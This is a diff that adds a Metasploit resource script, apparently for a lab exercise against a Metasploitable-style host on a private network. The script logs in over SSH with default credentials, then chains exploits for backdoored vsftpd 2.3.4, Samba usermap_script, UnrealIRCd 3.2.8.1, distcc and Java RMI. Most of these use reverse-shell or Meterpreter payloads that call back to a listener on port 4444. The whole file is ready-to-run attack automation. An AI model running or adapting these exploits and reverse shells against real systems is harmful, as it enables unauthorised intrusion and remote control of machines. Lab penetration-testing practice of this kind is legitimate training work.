@@ -1,0 +1,60 @@
+spool /tmp/part2-msf.log
+setg RHOSTS 192.168.175.135
+setg LHOST 192.168.175.131
+setg LPORT 4444
+setg ExitOnSession false
+
+echo === 2.6 auxiliary_scanner_ssh_login ===
+use auxiliary/scanner/ssh/ssh_login
+set USERNAME msfadmin
+set PASSWORD msfadmin
+set STOP_ON_SUCCESS true
+set CreateSession true
+run
+sleep 8
+sessions -l
+
+echo === 2.7 vsftpd_234_backdoor ===
+use exploit/unix/ftp/vsftpd_234_backdoor
+set PAYLOAD cmd/unix/interact
+set RPORT 21
+run
+sleep 25
+sessions -l
+
+echo === 2.8 samba_usermap_script ===
+use exploit/multi/samba/usermap_script
+set PAYLOAD cmd/unix/reverse
+set RPORT 445
+run
+sleep 25
+sessions -l
+
+echo === 2.9 unreal_ircd_3281_backdoor ===
+use exploit/unix/irc/unreal_ircd_3281_backdoor
+set PAYLOAD cmd/unix/reverse
+set RPORT 6667
+run
+sleep 25
+sessions -l
+
+echo === 2.10 distcc_exec ===
+use exploit/unix/misc/distcc_exec
+set PAYLOAD cmd/unix/reverse
+set RPORT 3632
+run
+sleep 25
+sessions -l
+
+echo === 2.11 java_rmi_server ===
+use exploit/multi/misc/java_rmi_server
+set PAYLOAD java/meterpreter/reverse_tcp
+set RPORT 1099
+run
+sleep 40
+sessions -l
+
+echo === 2.12 session inventory ===
+sessions -l
+spool off
+exit
